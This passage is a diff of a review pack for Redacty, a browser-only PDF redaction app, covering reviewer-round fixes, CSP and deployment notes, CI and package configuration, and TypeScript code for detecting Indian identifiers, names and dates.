@@ -38,7 +38,7 @@ Redacty:
 
 | Promise | Where it lives | How it's checked today |
 | --- | --- | --- |
-| The PDF never leaves the device | CSP `connect-src 'self'` (set in `vite.config.ts`, written to `dist/_headers`), no backend | `tests/e2e/privacy.spec.ts` and `security.spec.ts` record all requests; another test runs offline |
+| The PDF never leaves the device | CSP `connect-src 'self'` blocks other sites (set in `vite.config.ts`, also sent as a header from `dist/_headers` on Cloudflare Pages; production must use a host that honours `_headers`). It doesn't block the site's own origin, so the other half is that the origin is static files with no server code or functions | `privacy.spec.ts` records every request in a full journey and fails on anything but a body-less GET to the site itself; other tests run offline |
 | Nothing hidden survives export | `src/export/burn.ts`, `src/export/build.ts` | `tests/unit` export tests; `tests/e2e/redaction.spec.ts` |
 | A redaction never looks done unless it is | `src/export/verify.ts`, `src/ui/components/OutputPreview.tsx` | Download is only offered when all 6 checks pass |
 | Nothing is redacted automatically | `src/ui/components/SuggestionsPanel.tsx`, `src/state/` | e2e: suggestions start un-applied |
@@ -62,8 +62,8 @@ src/
   ui/         React components: home/, components/ (Viewer, SuggestionsPanel, OutputPreview), brand/
   lib/        small helpers (e.g. newId.ts: UUIDs that also work on plain http)
 tests/
-  unit/       Vitest (195 tests)
-  e2e/        Playwright (85 tests), fixtures are generated fake PDFs
+  unit/       Vitest (218 tests)
+  e2e/        Playwright (88 tests), fixtures are generated fake PDFs
 docs/         spec + threat model, architecture, build reports, phone testing, manual checklist
 showcase/     LinkedIn carousel (pptx + pdf) and post text; not part of the app
 ```
@@ -140,12 +140,12 @@ Redacty ships only when every outside reviewer (GPT, Gemini, and any other we ad
 each review, what was decided about every finding, and why. Reviewers: please check the "Fixed" items in the code and
 say whether you agree with the "Declined" and "Later" decisions.
 
-Status: **round 1 done, round 2 needed** (both reviewers to re-check against the current code).
+Status: **round 2 done, round 3 needed** (both reviewers to re-check against the current code).
 
-| Reviewer | Round 1 verdict | Round 2 verdict |
-| --- | --- | --- |
-| Gemini | Strong, with UX defects and E2E blind spots | pending |
-| GPT | Not launch-ready yet; freeze features, fix reliability | pending |
+| Reviewer | Round 1 verdict | Round 2 verdict | Round 3 verdict |
+| --- | --- | --- | --- |
+| Gemini | Strong, with UX defects and E2E blind spots | Not yet | pending |
+| GPT | Not launch-ready yet; freeze features, fix reliability | Not yet | pending |
 
 ## Round 1 (10 Dec 2026)
 
@@ -193,9 +193,51 @@ GPT recommended freezing features until reliability is approved. These are good 
 - A "For rental KYC only, Dec 2026" stamp across the page (Gemini).
 - Hindi and other Indian scripts in OCR (Gemini). Today the app warns that scans can be misread.
 - Detecting signed PDFs specifically. Today the export dialog warns everyone.
-- An overall memory budget for very large, image-heavy exports (GPT). Pages are already rendered one at a time and freed.
+- ~~An overall memory budget for very large, image-heavy exports (GPT).~~ Done in round 2 (H2 below).
 - Five task-based usability sessions (GPT): plan in `docs/usability-test-plan.md`.
 - A first-use "pinch to zoom" hint on phones (GPT).
+
+## Round 2 (11 Dec 2026)
+
+Both reviewers said "not yet". Every finding was checked against the code before deciding. G = Gemini, P = GPT.
+
+### Fixed
+
+| Finding | What changed | Proof |
+| --- | --- | --- |
+| P-H1: Cancel ignored while the new file is checked | The final check looks at Cancel before opening the file, between every page and before the last step. A cancel there always ends as "cancelled", never as a result or a failed check. | `tests/unit/verifyFixtures.test.ts` "stops with a cancel wherever Cancel lands": presses Cancel at the 1st, 2nd, 3rd, 4th, 5th, 50th, second-to-last and last point the check looks, on the 100-page fixture. Every one must end as a cancel. |
+| P-H2: no whole-document memory ceiling | The finished page images may use at most 1/16 of the device's memory (96 to 512 MB), or 150 MB on phones and 400 MB on computers when the browser doesn't say. Past that, export stops with advice (fewer pages, or Smaller file). | `tests/unit/export.test.ts` "whole-document memory ceiling" |
+| P-H3: CSP wording overclaimed "same origin" | Privacy page, `vite.config.ts`, brief and deploy doc now say what is true: the page can only talk to the site it came from, and that site is plain files with nothing that could accept an upload. GitHub Pages is marked "not for the public launch" because it ignores `_headers`. | `tests/e2e/privacy.spec.ts` "a whole journey sends nothing anywhere, and breaks no security rule": only GET/HEAD, no request body, no CSP violations |
+| P-M1: fingerprint computed when Remember is off | Only computed when Remember is on. | code: `src/pdf/load.ts`, `src/state/useDocument.ts` |
+| P-M3, G-High: address rule needed a digit written as `\\d`; spilled into the next column | Fixed the check (a digit or a comma). Wide same-line gaps are now a column break that no rule crosses. | `tests/unit/round2Rules.test.ts`, `tests/unit/detect.test.ts` "marks a wide gap (a column break) with a tab" |
+| P-M4: impossible dates (31/02) suggested | Real calendar check, leap years included; month-name dates checked too. | `round2Rules.test.ts` |
+| P-M5, G-High: output name could carry the original name (hyphen names slipped past the check) | Default name is always `redacted-document.pdf`. The user can rename; a private-looking name still gets a warning, now with `-` and `_` treated as spaces. | `tests/unit/export.test.ts` "output file name" |
+| P-M6: barcode scan that skipped a page said "done" | Three states: done, partial (names the pages it couldn't check), error. | `tests/unit/barcodeScan.test.ts` |
+| P-M7: no phone test for a first scan opened offline | Added. | `tests/e2e/mobile.spec.ts` "a first scan opened offline" |
+| G: names after Mr/Mrs/Shri/Smt not found | Titles allowed before a name. | `round2Rules.test.ts` |
+| G: "15 JAN 1990" in capitals missed | Capital month names accepted. | `round2Rules.test.ts` |
+| G: OCR read "DISABILITY" as a PAN | OCR PAN needs real digits where a PAN has them; OCR Aadhaar needs at least 8 real digits. | `round2Rules.test.ts` |
+| G: one failed barcode load broke it for the session | A failed load is forgotten so the next try starts fresh; a failed read resets the reader once and retries. | code: `src/detect/barcodes.ts` |
+| G: two OCR runs could interleave in one worker; Cancel ignored mid-page; deep scan used the original rotation | OCR calls queue; Cancel checked inside the page; deep scan uses the rotation on screen. | code: `src/ocr/ocr.ts`, `src/detect/ocrScan.ts`, `Viewer.tsx` |
+| G: final check missed some structures | Also rejects `/ObjStm`, `/XFA`, `/RichMedia`, `/Launch`, `/URI`, `/GoToR`, `/SubmitForm`; decodes `#hh` name escapes; asks PDF.js for annotations, attachments, scripts, bookmarks, form fields and the AcroForm/XFA/signature/encryption flags. | `tests/unit/verifyFixtures.test.ts`: fixtures 05, 08, 09, 10 must fail |
+| G: result screen cramped on phones; blank if the preview fails | Report folds away on phones ("See report"); a clear message if the preview can't be drawn. | `tests/e2e/mobile.spec.ts`, `share.spec.ts` |
+| G: Email tile raced the download | The download starts first, the mail app opens a moment later. | `tests/e2e/share.spec.ts` |
+| G: nested dialogs both handled Tab/Escape | Only the top dialog does. | code: `src/ui/useFocusTrap.ts` |
+| G: a pending password prompt could survive opening another file | Cleared first. | code: `src/state/useDocument.ts` |
+| P: independent PDF check in CI | `.github/workflows/ci.yml` installs Poppler; the export test fails in CI if it's missing instead of skipping. | `tests/e2e/export.spec.ts` |
+| P, G: pack missing files and real test output | Pack now includes the extra source, every new test file, `package.json`, CI, deploy notes and the runners' own output. | this pack |
+
+### Checked, no change needed
+
+- P-M2 "inline styles are blocked by `style-src 'self'`": not so. React sets styles through the CSSOM, which CSP allows; only `style="…"` attributes are blocked. A test proves both halves: `tests/e2e/privacy.spec.ts` "React sets style values in a way the security policy allows (the export bar really moves)", which also checks that a `style` attribute is refused.
+- P: IFSC "a product decision to revisit". Kept: it is a suggestion the user approves like every other, never applied on its own, and the "keep what they need to check" note sits above the list.
+
+### Still open, and who owns it
+
+- Five task-based usability sessions (P): a pre-launch gate run by the maker, plan in `docs/usability-test-plan.md`.
+- Testing on real low-memory phones: needs real devices, not possible in this build environment.
+- Feature freeze continues; the round 1 "Later" list stands.
+
 
 ---
 
@@ -269,14 +311,140 @@ Full version in [phase-1-spec.md](phase-1-spec.md).
   annotations, forms, JavaScript, attachments, outlines, open actions. Fixture 22 plants seven kinds of hidden text and
   the test checks none survives, byte by byte and with poppler.
 - **Leak at box edges**: boxes are snapped outward to whole pixels plus a 1 px margin, then every box pixel is checked.
-- **Leak through the file name**: if the name contains an identifier, the download is called `redacted-document.pdf`.
+- **Leak through the file name**: the original name is never reused; the download is called `redacted-document.pdf` unless the person renames it, and the export dialog warns if a typed name looks like it holds an identifier.
 - **Leak through storage**: nothing stored by default. "Remember my boxes" stores positions only, 7-day expiry, Forget.
 - **Malicious PDF**: PDF.js runs in a worker with scripting and XFA off; annotations render as pixels only.
 - **Clickjacking / framing**: `frame-ancestors 'none'` and `X-Frame-Options: DENY` via `_headers` (host-dependent).
 
 ---
 
+<!-- docs/deploy.md -->
+
+# Deploying Redacty
+
+The build is static files. `npm run build` puts everything in `dist/` (about 220 files, 22 MB, largest file 3.9 MB).
+
+## Recommended: Cloudflare Pages (free)
+
+Why: it sends the security headers in `dist/_headers` as real HTTP headers (CSP with `frame-ancestors`, HSTS,
+no-referrer, nosniff). GitHub Pages can't send custom headers, so it only gets the CSP meta tag.
+
+Free plan limits that matter (checked December 2026, https://developers.cloudflare.com/pages/platform/limits/):
+20,000 files per site, 25 MiB per file, 500 builds a month, 1 build at a time. Redacty is well inside all of them.
+
+Steps (needs your Cloudflare account):
+
+1. Cloudflare dashboard > Workers & Pages > Create > Pages > Connect to Git > pick `FireBird1195/redacty`.
+2. Framework preset: None. Build command: `npm run build`. Output directory: `dist`.
+3. Environment variable: `NODE_VERSION` = `22`.
+4. Deploy. You get `https://<project>.pages.dev`. A custom domain is optional.
+
+After deploying, check:
+
+- https://securityheaders.com with your URL: expect CSP, X-Frame-Options, HSTS, Referrer-Policy and more.
+- Open the site, DevTools > Network, redact a file: only requests to your own domain.
+- Turn off Wi-Fi after the start screen loads: opening, redacting and exporting still work.
+
+## Not for the public launch: GitHub Pages
+
+The public site must be on a host that sends `dist/_headers` (Cloudflare Pages or Netlify), and must not have any
+server functions turned on: the privacy promise relies on the site being plain files. GitHub Pages is fine for a
+private preview only. It works because the build uses relative paths. You lose the header-based protections (framing protection, HSTS
+settings); the CSP still applies through the meta tag.
+
+---
+
 # Source
+
+## `package.json`
+
+```json
+{
+  "name": "redacty",
+  "private": true,
+  "version": "0.2.0",
+  "type": "module",
+  "scripts": {
+    "postinstall": "node scripts/copy-runtime-assets.mjs",
+    "predev": "node scripts/copy-runtime-assets.mjs",
+    "dev": "vite",
+    "prebuild": "node scripts/copy-runtime-assets.mjs",
+    "build": "tsc -b && vite build",
+    "preview": "vite preview",
+    "lint": "oxlint",
+    "typecheck": "tsc -b",
+    "test": "vitest run",
+    "test:watch": "vitest",
+    "test:e2e": "npm run build && playwright test",
+    "fixtures": "node scripts/make-fixtures.ts",
+    "sample": "node scripts/make-sample.ts"
+  },
+  "dependencies": {
+    "@cantoo/pdf-lib": "2.11.1",
+    "@fontsource-variable/inter-tight": "5.3.1",
+    "@fontsource-variable/public-sans": "5.3.1",
+    "@fontsource/courier-prime": "5.3.1",
+    "@fontsource/ibm-plex-mono": "5.3.2",
+    "@tesseract.js-data/eng": "1.0.0",
+    "pdfjs-dist": "6.5.438",
+    "react": "19.3.1",
+    "react-dom": "19.3.1",
+    "tesseract.js": "7.0.0",
+    "zxing-wasm": "3.1.8"
+  },
+  "devDependencies": {
+    "@playwright/test": "1.65.2",
+    "@tailwindcss/vite": "4.3.5",
+    "@types/node": "^26.6.6",
+    "@types/react": "^19.3.0",
+    "@types/react-dom": "^19.3.0",
+    "@vitejs/plugin-react": "^6.3.0",
+    "jsdom": "31.0.1",
+    "oxlint": "^1.94.0",
+    "tailwindcss": "4.3.5",
+    "typescript": "~7.0.2",
+    "vite": "^8.4.0",
+    "vitest": "5.1.2"
+  },
+  "description": "Privacy-first PDF redaction that runs entirely in your browser.",
+  "license": "MIT",
+  "engines": {
+    "node": "^22.22.2 || ^24.15.0 || >=26.0.0"
+  }
+}
+```
+
+## `.github/workflows/ci.yml`
+
+```yaml
+name: CI
+
+on:
+  push:
+    branches: [main]
+  pull_request:
+
+jobs:
+  test:
+    runs-on: ubuntu-latest
+    timeout-minutes: 30
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/setup-node@v4
+        with:
+          node-version: 24
+          cache: npm
+      # A second, independent PDF engine for the export tests.
+      - run: sudo apt-get update && sudo apt-get install -y poppler-utils
+      - run: npm ci
+      - run: npm run lint
+      - run: npm run typecheck
+      - run: npm test -- --reporter=verbose
+      - run: npx playwright install --with-deps chromium
+      - run: npm run test:e2e -- --trace off
+        env:
+          CI: '1'
+```
 
 ## `vite.config.ts`
 
@@ -290,8 +458,12 @@ import { defineConfig, type Plugin } from 'vite';
  * leaves your device".
  *
  * connect-src 'self' means scripts on this page can only talk to our own
- * origin, and our origin only serves static files. Even if a dependency tried
- * to upload something, the browser would block it.
+ * origin: the browser blocks any attempt to reach another site. It does NOT
+ * stop a request to our own origin, so the second half of the promise is
+ * that the origin is plain static files with nothing that accepts an upload
+ * (no server code, no functions), and the browser tests fail on any request
+ * that isn't a body-less GET. The policy and the static host together keep
+ * the file on the device; neither alone would.
  *
  * It is injected only into the production build, because Vite's dev server
  * needs inline scripts and a WebSocket for hot reloading.
@@ -419,7 +591,7 @@ export interface OpenPdfOptions {
   password?: string;
   maxPages?: number;
   signal?: AbortSignal;
-  /** Work out the file's fingerprint now. Only "Remember my boxes" needs it, so it's skipped when that is off. */
+  /** Work out the file's fingerprint (opt-in). Only "Remember my boxes" needs it. */
   fingerprint?: boolean;
 }
 
@@ -496,7 +668,7 @@ export async function openPdf(bytes: Uint8Array, options: OpenPdfOptions): Promi
     return {
       info: {
         id: newId(),
-        fingerprint: options.fingerprint === false ? undefined : await fingerprintOf(bytes),
+        fingerprint: options.fingerprint === true ? await fingerprintOf(bytes) : undefined,
         fileName: options.fileName,
         fileSizeBytes: bytes.length,
         pageCount: proxy.numPages,
@@ -605,6 +777,8 @@ export function useDocument() {
     async (file: File) => {
       // Loading shows at once, and picking another file or closing while this
       // one is still being read cancels it.
+      // A new file replaces any password-protected one still waiting for its password.
+      pending.current = null;
       const controller = begin(file.name);
       try {
         // Check the size before reading, so a huge file is never loaded.
@@ -755,12 +929,41 @@ import type { PDFDocumentProxy } from '../pdf/pdfjs';
 import type { DetectionCandidate } from '../types/detection';
 import type { PageInfo } from '../types/pdf';
 
+/**
+ * done: every page checked. partial: some pages couldn't be checked (named in
+ * failedPages, 0-based) and the rest were. error: no page could be checked.
+ * A scan with any failed page is never reported as done.
+ */
 export type BarcodeScanState =
   | { status: 'waiting' }
   | { status: 'scanning'; done: number; total: number; found: DetectionCandidate[] }
-  /** failedPages: 0-based indexes of pages that couldn't be checked. Never reported as a clean scan. */
-  | { status: 'done'; found: DetectionCandidate[]; failedPages: number[] }
+  | { status: 'done'; found: DetectionCandidate[] }
+  | { status: 'partial'; found: DetectionCandidate[]; failedPages: number[] }
   | { status: 'error'; found: DetectionCandidate[]; failedPages: number[] };
+
+export type BarcodeScanResult = Extract<BarcodeScanState, { status: 'done' | 'partial' | 'error' }>;
+
+/** Checks each page in turn; a page that fails is recorded and the rest still run. Returns null if cancelled. */
+export async function scanEveryPage(
+  total: number,
+  scanPage: (i: number) => Promise<DetectionCandidate[]>,
+  opts: { cancelled?: () => boolean; onProgress?: (done: number, found: DetectionCandidate[]) => void } = {},
+): Promise<BarcodeScanResult | null> {
+  const found: DetectionCandidate[] = [];
+  const failedPages: number[] = [];
+  for (let i = 0; i < total; i++) {
+    if (opts.cancelled?.()) return null;
+    opts.onProgress?.(i, [...found]);
+    try {
+      found.push(...(await scanPage(i)));
+    } catch {
+      failedPages.push(i);
+    }
+  }
+  if (opts.cancelled?.()) return null;
+  if (failedPages.length === 0) return { status: 'done', found };
+  return { status: failedPages.length === total ? 'error' : 'partial', found, failedPages };
+}
 
 /**
  * Looks for QR codes and barcodes after the text check finishes, so text
@@ -771,26 +974,235 @@ export function useBarcodeScan(proxy: PDFDocumentProxy, pages: PageInfo[], start
   useEffect(() => {
     if (!start) return;
     let cancelled = false;
-    (async () => {
-      const found: DetectionCandidate[] = [];
-      const failedPages: number[] = [];
-      for (let i = 0; i < pages.length; i++) {
-        if (cancelled) return;
-        setState({ status: 'scanning', done: i, total: pages.length, found: [...found] });
-        try {
-          found.push(...(await findBarcodesOnPage(proxy, pages[i])));
-        } catch {
-          failedPages.push(i);
-        }
-      }
-      if (cancelled) return;
-      setState({ status: failedPages.length === pages.length ? 'error' : 'done', found, failedPages });
-    })();
+    void scanEveryPage(pages.length, (i) => findBarcodesOnPage(proxy, pages[i]), {
+      cancelled: () => cancelled,
+      onProgress: (done, found) => setState({ status: 'scanning', done, total: pages.length, found }),
+    }).then((result) => {
+      if (result) setState(result);
+    });
     return () => {
       cancelled = true;
     };
   }, [proxy, pages, start]);
   return state;
+}
+```
+
+## `src/detect/normalize.ts`
+
+```ts
+import type { TextRun } from '../pdf/text';
+
+/**
+ * Rebuilds searchable page text from the pieces PDF.js gives us, while
+ * remembering where every character came from.
+ *
+ * Why this matters: an identifier like "ABCPT1234Q" may be stored as three
+ * separate pieces ("ABCPT", "1234", "Q"). If we searched each piece on its
+ * own, we'd miss it. So we join pieces into one string, decide whether a gap
+ * between pieces is a real space, and keep a map from each character back to
+ * (piece, character position) so a match can be turned into a box on the page.
+ *
+ * Normalisation (NFKC) also turns look-alike characters into plain ones:
+ * full-width digits "１２３" become "123", non-breaking spaces become spaces,
+ * and various dashes become "-". Without this, regexes miss real identifiers.
+ */
+export interface CharSource {
+  run: number;
+  /** Character position within the run's original string. */
+  index: number;
+}
+
+export interface PageText {
+  text: string;
+  /** For each character of `text`: its source, or null for an inserted space or line break. */
+  sources: (CharSource | null)[];
+}
+
+const DASHES = /[‐-―−﹘﹣－]/g;
+const SPACES = /[  -​  　]/g;
+
+export function normalizeChar(ch: string): string {
+  return ch.normalize('NFKC').replace(DASHES, '-').replace(SPACES, ' ');
+}
+
+/** Same line if their vertical centres are close relative to font size. */
+function sameLine(a: TextRun, b: TextRun): boolean {
+  const ca = (a.box.top + a.box.bottom) / 2;
+  const cb = (b.box.top + b.box.bottom) / 2;
+  return Math.abs(ca - cb) < 0.5 * Math.max(a.size, b.size);
+}
+
+export function buildPageText(runs: TextRun[]): PageText {
+  let text = '';
+  const sources: (CharSource | null)[] = [];
+  const push = (s: string, src: CharSource | null) => {
+    text += s;
+    for (let i = 0; i < s.length; i++) sources.push(src);
+  };
+
+  runs.forEach((run, r) => {
+    if (r > 0 && run.str.length > 0) {
+      const prev = runs[r - 1];
+      const lastChar = text[text.length - 1];
+      if (prev.hasEOL || !sameLine(prev, run)) {
+        if (lastChar !== '\n') push('\n', null);
+      } else {
+        // On the same line: insert a space only for a visible gap.
+        const gap = run.box.left - prev.box.right;
+        const size = Math.max(prev.size, run.size);
+        const separate = run.isWord || gap > 0.15 * size;
+        // A wide gap is a column break ("Address ...      Pay date ..."): mark
+        // it with a tab, so a value never runs on into the next column.
+        if (gap > 2 * size && lastChar !== '\t') {
+          if (lastChar === ' ') {
+            text = text.slice(0, -1);
+            sources.pop();
+          }
+          push('\t', null);
+        } else if (separate && lastChar !== ' ' && lastChar !== '\t' && run.str[0] !== ' ') push(' ', null);
+      }
+    }
+    for (let i = 0; i < run.str.length; i++) push(normalizeChar(run.str[i]), { run: r, index: i });
+    if (run.hasEOL && run.str.length > 0) push('\n', null);
+  });
+
+  return { text, sources };
+}
+
+/** True if the page has essentially no extractable text (likely a scan). */
+export function looksLikeNoText(runs: TextRun[]): boolean {
+  const chars = runs.reduce((n, r) => n + r.str.replace(/\s/g, '').length, 0);
+  return chars < 3;
+}
+```
+
+## `src/detect/match.ts`
+
+```ts
+import { clampRect, pdfRectToNormalized } from '../geometry/coords';
+import type { TextRun } from '../pdf/text';
+import type { DetectionCandidate } from '../types/detection';
+import type { NormalizedRect } from '../types/redaction';
+import { buildPageText, type CharSource } from './normalize';
+import { RULES } from './rules';
+import { conservativeCharSpan } from './charWidths';
+
+/**
+ * Extra margin around each match, as a fraction of font size. Covering a
+ * little too much is safe; covering too little leaves part of a digit visible.
+ * Horizontal margin is larger because letter positions inside a text piece
+ * are estimated (see charWidths.ts).
+ */
+const PAD_X = 0.3;
+const PAD_Y = 0.1;
+
+interface RawMatch {
+  start: number;
+  end: number;
+  text: string;
+  rule: (typeof RULES)[number];
+  validation: DetectionCandidate['validation'];
+}
+
+/** Runs every rule over the page text; resolves overlaps by rule priority. */
+export function findMatches(text: string, opts: { ocr?: boolean } = {}): RawMatch[] {
+  const all: RawMatch[] = [];
+  for (const rule of RULES) {
+    if (rule.ocrOnly && !opts.ocr) continue;
+    for (const m of text.matchAll(rule.pattern)) {
+      // Context rules match "label + value" but only the value is sensitive.
+      const [start, rawEnd] = rule.group ? m.indices![rule.group]! : [m.index, m.index + m[0].length];
+      // Sentence punctuation after a value ("… ASHA TESTUSER.") isn't part of it.
+      let end = rawEnd;
+      while (end > start + 1 && '.,;:'.includes(text[end - 1])) end--;
+      const value = text.slice(start, end);
+      const validation = rule.validate(value);
+      if (validation) all.push({ start, end, text: value, rule, validation });
+    }
+  }
+  all.sort((a, b) => a.rule.priority - b.rule.priority || a.start - b.start);
+  const kept: RawMatch[] = [];
+  for (const m of all) {
+    if (!kept.some((k) => m.start < k.end && k.start < m.end)) kept.push(m);
+  }
+  return kept.sort((a, b) => a.start - b.start);
+}
+
+/**
+ * Turns the characters of one match into boxes on the page.
+ *
+ * Characters from the same text piece become one box. Within a piece we
+ * estimate letter positions from typical letter widths (PDF.js only gives the
+ * width of the whole piece), then add a safety margin.
+ */
+export function matchToRects(
+  sources: (CharSource | null)[],
+  start: number,
+  end: number,
+  runs: TextRun[],
+  view: [number, number, number, number],
+): NormalizedRect[] {
+  const byRun = new Map<number, { min: number; max: number }>();
+  for (let i = start; i < end; i++) {
+    const s = sources[i];
+    if (!s) continue;
+    const r = byRun.get(s.run);
+    if (r) {
+      r.min = Math.min(r.min, s.index);
+      r.max = Math.max(r.max, s.index);
+    } else byRun.set(s.run, { min: s.index, max: s.index });
+  }
+  const rects: NormalizedRect[] = [];
+  for (const [runIndex, { min, max }] of byRun) {
+    const run = runs[runIndex];
+    const w = run.box.right - run.box.left;
+    const span = conservativeCharSpan(run.str, min, max);
+    const left = run.box.left + w * span.from - PAD_X * run.size;
+    const right = run.box.left + w * span.to + PAD_X * run.size;
+    const pdf = { left, right, bottom: run.box.bottom - PAD_Y * run.size, top: run.box.top + PAD_Y * run.size };
+    rects.push(clampRect(pdfRectToNormalized(pdf, view)));
+  }
+  return mergeSameLine(rects);
+}
+
+/** Merges boxes that sit side by side on one line into a single box. */
+function mergeSameLine(rects: NormalizedRect[]): NormalizedRect[] {
+  const sorted = [...rects].sort((a, b) => a.y - b.y || a.x - b.x);
+  const out: NormalizedRect[] = [];
+  for (const r of sorted) {
+    const last = out[out.length - 1];
+    const overlapY = last && Math.min(last.y + last.height, r.y + r.height) - Math.max(last.y, r.y);
+    if (last && overlapY > 0.5 * Math.min(last.height, r.height)) {
+      const x1 = Math.min(last.x, r.x);
+      const y1 = Math.min(last.y, r.y);
+      const x2 = Math.max(last.x + last.width, r.x + r.width);
+      const y2 = Math.max(last.y + last.height, r.y + r.height);
+      out[out.length - 1] = { x: x1, y: y1, width: x2 - x1, height: y2 - y1 };
+    } else out.push(r);
+  }
+  return out;
+}
+
+export function detectOnPage(
+  runs: TextRun[],
+  view: [number, number, number, number],
+  page: number,
+  /** Ids are stable across scans (same file, same match), so "Scan again" keeps decisions. */
+  idPrefix = 'text',
+): DetectionCandidate[] {
+  const { text, sources } = buildPageText(runs);
+  // Text read from images gets extra rules that forgive look-alike characters.
+  const ocr = runs.some((r) => r.isWord);
+  return findMatches(text, { ocr }).map((m) => ({
+    id: `${idPrefix}-${page}-${m.start}-${m.end}`,
+    page,
+    category: m.rule.category,
+    matchedText: m.text.replace(/\n/g, ''),
+    rects: matchToRects(sources, m.start, m.end, runs, view),
+    validation: m.validation,
+    ...(m.rule.evidence ? { evidence: m.rule.evidence } : {}),
+  }));
 }
 ```
 
@@ -813,13 +1225,19 @@ const toLetter = (c: string) => (AS_LETTER[c] ?? c).toUpperCase();
 export function ocrPan(token: string): string | null {
   const t = token.replace(/\s/g, '');
   if (t.length !== 10) return null;
+  // At least one real digit where the digits go, so a word like DISABILITY
+  // (I, L, I, T read as 1117) is never taken for a PAN.
+  if (!/\d/.test(t.slice(5, 9))) return null;
   const fixed = [...t].map((c, i) => (i >= 5 && i <= 8 ? toDigit(c) : toLetter(c))).join('');
   return new RegExp(`^[A-Z]{3}[${PAN_HOLDER_TYPES}][A-Z]\\d{4}[A-Z]$`).test(fixed) ? fixed : null;
 }
 
 /** Reads a 12-digit OCR token as an Aadhaar number, fixing look-alikes. */
 export function ocrAadhaar(token: string): string | null {
-  const fixed = [...token.replace(/[\s-]/g, '')].map(toDigit).join('');
+  const raw = token.replace(/[\s-]/g, '');
+  // Mostly real digits: look-alike letters fix a few misreads, not a whole word.
+  if ((raw.match(/\d/g) ?? []).length < 8) return null;
+  const fixed = [...raw].map(toDigit).join('');
   return /^\d{12}$/.test(fixed) && aadhaarValid(fixed) ? fixed : null;
 }
 
@@ -857,25 +1275,41 @@ export interface Rule {
   evidence?: string;
 }
 
-const MONTHS = 'Jan(?:uary)?|Feb(?:ruary)?|Mar(?:ch)?|Apr(?:il)?|May|June?|July?|Aug(?:ust)?|Sep(?:t(?:ember)?)?|Oct(?:ober)?|Nov(?:ember)?|Dec(?:ember)?';
+const MONTH_NAMES = 'Jan(?:uary)?|Feb(?:ruary)?|Mar(?:ch)?|Apr(?:il)?|May|June?|July?|Aug(?:ust)?|Sep(?:t(?:ember)?)?|Oct(?:ober)?|Nov(?:ember)?|Dec(?:ember)?';
+// Also in capitals ("14 AUG 1995"), as on bank statements and passports.
+const MONTHS = `${MONTH_NAMES}|${MONTH_NAMES.toUpperCase()}`;
 const DATE = `\\d{1,2}[/.-]\\d{1,2}[/.-](?:\\d{4}|\\d{2})|\\d{1,2}(?:st|nd|rd|th)?[ -](?:${MONTHS})\\.?,?[ -]\\d{4}|(?:${MONTHS})\\.? \\d{1,2},? \\d{4}|\\d{4}-\\d{2}-\\d{2}`;
 // Spaces between the words are optional because OCR often merges them ("Dateof Birth").
 const DOB_LABEL = `(?:D\\.? ?O\\.? ?B\\.?|(?:[Dd]ate|DATE|[Yy]ear|YEAR) ?(?:of|OF) ?(?:[Bb][il1]rth|BIRTH)|[Bb]irth ?[Dd]ate|[Bb]orn(?: on)?|जन्म ?(?:तिथि|की ?तारीख))`;
 
-/** A plausible calendar date: day 1-31, month 1-12, year 1900-2100 (numeric forms). */
+/** True if the day exists in that month and year (30 April, 29 February only in leap years). */
+function realDay(y: number, m: number, d: number): boolean {
+  if (m < 1 || m > 12 || d < 1) return false;
+  const days = [31, y % 4 === 0 && (y % 100 !== 0 || y % 400 === 0) ? 29 : 28, 31, 30, 31, 30, 31, 31, 30, 31, 30, 31];
+  return d <= days[m - 1];
+}
+
+const MONTH_INDEX = ['jan', 'feb', 'mar', 'apr', 'may', 'jun', 'jul', 'aug', 'sep', 'oct', 'nov', 'dec'];
+
+/** A real calendar date, year 1900-2100. Numeric dates may be day/month or month/day. */
 export function plausibleDate(s: string): boolean {
+  const inRange = (y: number) => y >= 1900 && y <= 2100;
   const numeric = /^(\d{1,2})[/.-](\d{1,2})[/.-](\d{2}|\d{4})$/.exec(s);
   if (numeric) {
     const [a, b] = [Number(numeric[1]), Number(numeric[2])];
-    const year = numeric[3].length === 2 ? 2000 : Number(numeric[3]);
-    // Accept day/month or month/day order.
-    const ok = (d: number, m: number) => d >= 1 && d <= 31 && m >= 1 && m <= 12;
-    return (ok(a, b) || ok(b, a)) && year >= 1900 && year <= 2100;
+    const yy = Number(numeric[3]);
+    // Two-digit years: 30-99 are 1900s, 00-29 are 2000s.
+    const year = numeric[3].length === 2 ? (yy >= 30 ? 1900 + yy : 2000 + yy) : yy;
+    return inRange(year) && (realDay(year, b, a) || realDay(year, a, b));
   }
   const iso = /^(\d{4})-(\d{2})-(\d{2})$/.exec(s);
-  if (iso) return Number(iso[1]) >= 1900 && Number(iso[1]) <= 2100 && Number(iso[2]) <= 12 && Number(iso[3]) <= 31;
+  if (iso) return inRange(Number(iso[1])) && realDay(Number(iso[1]), Number(iso[2]), Number(iso[3]));
   const year = /(\d{4})$/.exec(s);
-  return !!year && Number(year[1]) >= 1900 && Number(year[1]) <= 2100;
+  if (!year || !inRange(Number(year[1]))) return false;
+  // Month-name forms: "14 Aug 1995", "Aug 14, 1995".
+  const month = MONTH_INDEX.findIndex((m) => s.toLowerCase().includes(m)) + 1;
+  const day = /(?:^|\D)(\d{1,2})(?:st|nd|rd|th)?(?=\D)/.exec(s);
+  return month > 0 && day ? realDay(Number(year[1]), month, Number(day[1])) : true;
 }
 
 /** Words that follow a "Name" label but are labels themselves, not names. */
@@ -892,6 +1326,9 @@ const NAME_WORD = `[A-Z](?:\\.|[A-Za-z'-]*)`;
 const LABEL_WORDS = 'employee id department designation date pan aadhaar email mobile phone dob code no number gender address account bank uan ifsc pay emp grade location joining branch customer client member policy folio ref reference nominee relation status statement period type'.split(' ');
 const ci = (w: string) => w.replace(/[a-z]/g, (c) => `[${c.toUpperCase()}${c}]`);
 const NOT_A_LABEL = `(?!(?:${LABEL_WORDS.map(ci).join('|')})(?![A-Za-z]))`;
+// A title before the name ("Mr. Rohan Mehta", "Smt Asha Devi") is skipped:
+// it isn't private, and the name after it is what gets boxed.
+const TITLE = `(?:(?:Mr|Mrs|Ms|Miss|Mx|Dr|Shri|Smt|Sri|Kum|Prof|MR|MRS|MS|MISS|DR|SHRI|SMT|SRI|KUM|PROF)\\.?[ \\t]+)?`;
 const NAME_VALUE = `${NAME_WORD}(?: ${NOT_A_LABEL}${NAME_WORD}){1,4}(?![A-Za-z0-9-])`;
 
 const SEP = '[ -]?';
@@ -1035,7 +1472,7 @@ export const RULES: Rule[] = [
     // A capitalised name right after a "Name" label, e.g. "Employee name: Asha
